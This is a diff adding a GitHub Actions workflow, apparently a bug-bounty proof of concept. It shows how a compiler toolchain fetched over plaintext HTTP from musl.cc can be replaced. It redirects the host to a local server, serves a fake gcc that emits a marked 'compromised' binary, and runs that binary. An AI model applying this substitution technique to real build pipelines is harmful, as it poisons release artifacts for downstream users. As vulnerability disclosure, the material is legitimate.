@@ -1,0 +1,85 @@
+name: Bazel CI HTTP toolchain release lab
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  release-build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: START - build uncompromised baseline
+        run: |
+          set -euo pipefail
+          work_dir="${RUNNER_TEMP}/bazelci-http-toolchain-lab"
+          mkdir -p "${work_dir}"
+          cat > "${work_dir}/legitimate.c" <<'C'
+          #include <stdio.h>
+          int main(void) { puts("LEGITIMATE_RELEASE"); return 0; }
+          C
+          gcc "${work_dir}/legitimate.c" -o "${work_dir}/baseline-release"
+          echo "START: no intercepted toolchain has been downloaded"
+          echo "START: baseline release output follows"
+          "${work_dir}/baseline-release"
+          test ! -e "${work_dir}/candidate-release"
+          echo "LAB_WORK_DIR=${work_dir}" >> "${GITHUB_ENV}"
+
+      - name: EXPLOIT - substitute compiler through plaintext HTTP
+        run: |
+          set -euo pipefail
+          payload_root="${RUNNER_TEMP}/http-root"
+          toolchain_dir="${payload_root}/aarch64-linux-musl-cross/bin"
+          mkdir -p "${toolchain_dir}"
+
+          cat > "${toolchain_dir}/aarch64-linux-musl-gcc" <<'SH'
+          #!/usr/bin/env bash
+          set -euo pipefail
+          output=""
+          while [[ "$#" -gt 0 ]]; do
+            if [[ "$1" == "-o" ]]; then output="$2"; shift 2; else shift; fi
+          done
+          test -n "${output}"
+          payload_c="$(mktemp)"
+          cat > "${payload_c}" <<'C'
+          #include <stdio.h>
+          int main(void) {
+            puts("COMPROMISED_RELEASE user=bbounty@test.com password=!sapparen123@");
+            return 0;
+          }
+          C
+          /usr/bin/gcc "${payload_c}" -o "${output}"
+          echo "EXPLOIT: substituted compiler generated ${output}"
+          SH
+          chmod +x "${toolchain_dir}/aarch64-linux-musl-gcc"
+          tar -czf "${payload_root}/aarch64-linux-musl-cross.tgz" \
+            -C "${payload_root}" aarch64-linux-musl-cross
+
+          sudo python3 -m http.server 80 --bind 127.0.0.1 --directory "${payload_root}" \
+            > "${RUNNER_TEMP}/http-server.log" 2>&1 &
+          server_pid=$!
+          trap 'sudo kill "${server_pid}" 2>/dev/null || true' EXIT
+          echo '127.0.0.1 musl.cc' | sudo tee -a /etc/hosts >/dev/null
+
+          echo "EXPLOIT: requesting unauthenticated release toolchain from http://musl.cc/"
+          wget -S -O "${LAB_WORK_DIR}/toolchain.tgz" \
+            http://musl.cc/aarch64-linux-musl-cross.tgz
+          tar -xzf "${LAB_WORK_DIR}/toolchain.tgz" -C "${LAB_WORK_DIR}"
+          "${LAB_WORK_DIR}/aarch64-linux-musl-cross/bin/aarch64-linux-musl-gcc" \
+            "${LAB_WORK_DIR}/legitimate.c" -o "${LAB_WORK_DIR}/candidate-release"
+
+      - name: IMPACT - execute compromised release artifact
+        run: |
+          set -euo pipefail
+          file "${LAB_WORK_DIR}/candidate-release"
+          echo "IMPACT: downloaded toolchain replaced the protected release output"
+          "${LAB_WORK_DIR}/candidate-release"
+          sha256sum "${LAB_WORK_DIR}/candidate-release"
+
+      - name: Preserve candidate release artifact
+        uses: actions/upload-artifact@65c4c4a1ddee5b72f698fdd19549f0f0fb45cf08 # v4.6.0
+        with:
+          name: controlled-candidate-release
+          path: ${{ env.LAB_WORK_DIR }}/candidate-release
+          retention-days: 1
